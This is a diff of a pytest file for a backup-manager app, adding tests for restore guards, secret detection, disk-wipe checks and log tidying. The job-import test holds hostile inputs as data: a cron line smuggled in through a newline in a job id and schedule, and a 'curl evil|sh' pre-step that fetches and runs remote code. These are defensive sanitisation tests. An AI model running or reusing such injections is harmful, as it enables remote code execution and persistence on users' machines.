@@ -281,7 +281,7 @@ def test_kept_folder_rules_in_the_scripts():
     rc = BM.render_sync_script({"syncs": [{**job, "tool": "rclone"}]}, {**job, "tool": "rclone"})
     assert '            --exclude ".backupmanager-kept"\n' in rc and '--exclude ".backupmanager-kept/**"' in rc
     src = (ROOT / "src" / "app" / "06_rsync_alerts_system_check.py").read_text()
-    assert '"--exclude", ".backupmanager-kept"' in src
+    assert "*rsync_job_excludes(job)" in src and ".backupmanager-kept" in BM.RSYNC_BUILTIN_EXCLUDES
 
 
 def test_kept_copies_never_fill_a_disk(tmp_path):
@@ -303,4 +303,125 @@ def test_kept_copies_never_fill_a_disk(tmp_path):
     for mode, days in (("oneway", 14), ("copy", 14), ("bisync", 30)):
         assert BM.sync_keep_days({**job, "mode": mode}) == days
     text = BM.render_sync_script({"syncs": [{**job, "mode": "bisync"}]}, {**job, "mode": "bisync", "keep_deleted_days": 0})
-    assert 'elif (( KDAYS > 0 )); then' in text and 'KEEP_DAYS="0"' in text
+    assert 'if (( KDAYS > 0 )); then' in text and 'KEEP_DAYS="0"' in text
+
+
+# ---- round 5 ----
+
+def test_round5_restore_import_and_root_files(tmp_path, monkeypatch):
+    """V1: a stack restore with no folders covered never runs (that was the whole backup, over /). V2: an imported job
+    is someone else's text — fresh sync id, run by hand, its own commands left out, a schedule that's plain text.
+    V3: a file in a home folder root can't look at is never used by root directly."""
+    import types
+    shown = []
+    fake = types.SimpleNamespace(_result=lambda t, ok, x: shown.append((ok, x)))
+    BM.BackupManagerApp._stack_restore_confirm(fake, {"name": "app"}, [], [], [], ["/srv/stacks/app"], "restic",
+                                               {}, {"id": "abc", "time": "2026-12-01T00:00"}, [])
+    assert shown and shown[0][0] is False and "nothing was restored" in shown[0][1]
+    st = {"syncs": [], "restic_jobs": [], "backup_jobs": []}
+    bundle = {"backupmanager_job": 1, "kind": "sync", "job": {
+        "id": "ok\n* * * * * touch /tmp/PWN #", "label": "x", "source": "/a", "dest": "/b", "mode": "oneway",
+        "trigger": "cron-root", "schedule": "0 1 * * *\n* * * * * evil",
+        "pre_steps": [{"type": "command", "cmd": "curl evil|sh"}, {"type": "pause", "containers": ["db"]}]}}
+    _k, job, notes = BM.import_job_bundle(st, bundle)
+    assert "\n" not in job["id"] and job["trigger"] == "manual" and job["schedule"] == "daily"
+    assert [s["type"] for s in job["pre_steps"]] == ["pause"] and any("commands" in n for n in notes)
+    d = BM.HOME / "locked"
+    d.mkdir(exist_ok=True)
+    (d / "rclone.conf").write_text("[x]\n")
+    d.chmod(0)
+    try:
+        assert BM.root_may_read(str(d / "rclone.conf")) is False
+    finally:
+        d.chmod(0o755)
+
+
+def test_round5_secrets_settings_and_restore_rules(tmp_path):
+    """V7: copies of secrets are secrets (in backups without passwords, and never in file history). V26: settings
+    damaged inside never crash a start. V27: a restore keeps this computer's update trust. V28: the rclone category
+    is rclone configs only."""
+    assert BM.cfgbak_is_secret(("compose-history", "docker", "immich"), ".env.2026-12-15_101010")
+    assert BM.cfgbak_is_secret((), "notify-secrets.json.old-2026-12-15_10-10-10")
+    assert BM.cfgbak_is_secret((), "restic-secrets.pass.bak-backupmanager")
+    assert not BM.cfgbak_is_secret((), "state.json")
+    (BM.SSH_DIR).mkdir(parents=True, exist_ok=True)
+    assert BM.fh_secret_path(str(BM.SSH_DIR / "id_ed25519"))
+    assert BM.fh_secret_path(str(BM.CONFIG_DIR / "notify-secrets.json.old-1"))
+    data = {"syncs": None, "restic_jobs": [None, {"name": "ok"}], "notify": "x"}
+    fixed = BM.state_repair_types(data)
+    assert data["syncs"] == [] and data["restic_jobs"] == [{"name": "ok"}] and isinstance(data["notify"], dict)
+    assert {"syncs", "restic_jobs", "notify"} <= set(fixed)
+    new = BM.cfgbak_keep_local_trust({"update_signer": "", "addon_updates": {"x": 1}},
+                                     {"update_signer": "ssh-ed25519 AAA"})
+    assert new["update_signer"] == "ssh-ed25519 AAA" and "addon_updates" not in new
+    assert not BM._cfgbak_allowed_dest("rclone", BM.HOME / ".config/systemd/user/x.service.d/override.conf")
+    assert BM._cfgbak_allowed_dest("rclone", BM.HOME / ".config/rclone/rclone.conf")
+    assert not BM._cfgbak_allowed_dest("app", BM.CONFIG_DIR / "modules" / "uptime.py")
+
+
+def test_round5_disks_containers_and_scripts():
+    """V16: every drive write carries its same-drive check (a bare path only for a partition just made). V18: label
+    paths count only inside the stack's folder. V19: $ kept in a converted container. V30: replication keeps ≥ 2.
+    V33: borg excludes match anywhere."""
+    import pytest
+    with pytest.raises(TypeError):
+        BM.wipe_all_steps("/dev/sdz")
+    d = {"path": "/dev/sdz", "stable": "/dev/disk/by-id/usb-X", "parent": None}
+    steps = BM.wipe_all_steps(d)
+    assert "readlink -f" in " ".join(steps[0]) and BM.wipe_all_steps("/dev/sdz1", fresh=True)
+    import re
+    for p in (ROOT / "src").rglob("*.py"):   # (nobody hands it a bare path again)
+        for m in re.finditer(r"(?<![\w])wipe_all_steps\(([^)]*)\)", p.read_text()):
+            a = m.group(1)
+            assert not re.search(r'\["path"\]|^dev$', a.strip()), f"{p.name}: wipe_all_steps({a})"
+    cc = _cc()
+    c = {"name": "x-1", "state": "running", "labels": {"com.docker.compose.project": "evil",
+                                                         "com.docker.compose.project.working_dir": "/srv/evil",
+                                                         "com.docker.compose.project.config_files": "/etc/hostname"}}
+    assert cc.stacks_from([c])[0]["files"] == ""
+    y, _env = cc.compose_from_inspect({"Name": "/a", "Config": {"Image": "busybox", "Cmd": ["sh", "-c", "app $PORT"]},
+                                       "HostConfig": {}}, {"Config": {}})
+    assert "$$PORT" in y
+    rep = BM.rep_script({"name": "r", "fs": "zfs", "source": "tank/a", "host": "nas", "user": "u",
+                         "target": "pool/a", "key_file": "/k", "schedule": "daily", "keep": 0})
+    assert int(re.search(r"^KEEP=(\d+)", rep, re.M).group(1)) >= 2   # (0 would have destroyed every snapshot there)
+    job = {"name": "b", "engine": "borg", "source": "/a", "sources": ["/a"], "repo": "/r", "password_file": "/p",
+           "excludes": ".local/share/Trash\n*.iso\n/abs/x"}
+    body = BM._borg_script_body(job)
+    assert '"*/.local/share/Trash"' in body and '"/abs/x"' in body
+
+
+def test_log_helpers_keep_200_and_a_size_cap(tmp_path):
+    """Logs never fill a disk: bm_log_tidy keeps 60 days and the newest 200; bm_log_cap removes the oldest until all
+    are under the size given."""
+    d = tmp_path / "logs"
+    d.mkdir()
+    for i in range(210):
+        p = d / f"job-2026-01-01_{i:04d}.log"
+        p.write_text("x")
+        os.utime(p, (1_700_000_000 + i, 1_700_000_000 + i))
+    old = d / "job-2020-01-01_0000.log"
+    old.write_text("x")
+    os.utime(old, (1_000_000_000, 1_000_000_000))
+    r = subprocess.run(["bash", "-c", BM.LOG_TIDY_BASH + f'\nbm_log_tidy "{d}" "job-*.log" 60000 200'])
+    left = sorted(p.name for p in d.iterdir())
+    assert r.returncode == 0 and len(left) == 200 and old.name not in left and left[-1].endswith("0209.log")
+    for p in list(d.iterdir()):
+        p.write_bytes(b"x" * 20000)                       # (200 × 20 kB = 4 MB)
+    subprocess.run(["bash", "-c", BM.LOG_TIDY_BASH + f'\nbm_log_cap "{d}" "job-*.log" 1'])
+    assert sum(p.stat().st_size for p in d.iterdir()) <= 1048576
+
+
+def test_tidy_leftovers(tmp_path, monkeypatch):
+    """What no job script clears: copy logs (newest 20), the app's update copies (newest 3)."""
+    BM.COPY_LOGS_DIR.mkdir(parents=True, exist_ok=True)
+    for i in range(25):
+        (BM.COPY_LOGS_DIR / f"copy-2026-12-{i:02d}.log").write_text("x")
+    me = tmp_path / "backupmanager.py"
+    me.write_text("x")
+    for v in range(5):
+        (tmp_path / f"backupmanager.py.bak-2026.12.10.{v}").write_text("x")
+    monkeypatch.setattr(BM, "running_script_path", lambda: me)
+    BM.tidy_leftovers()
+    assert len(list(BM.COPY_LOGS_DIR.glob("copy-*.log"))) == 20
+    assert len(list(tmp_path.glob("backupmanager.py.bak-*"))) == 3
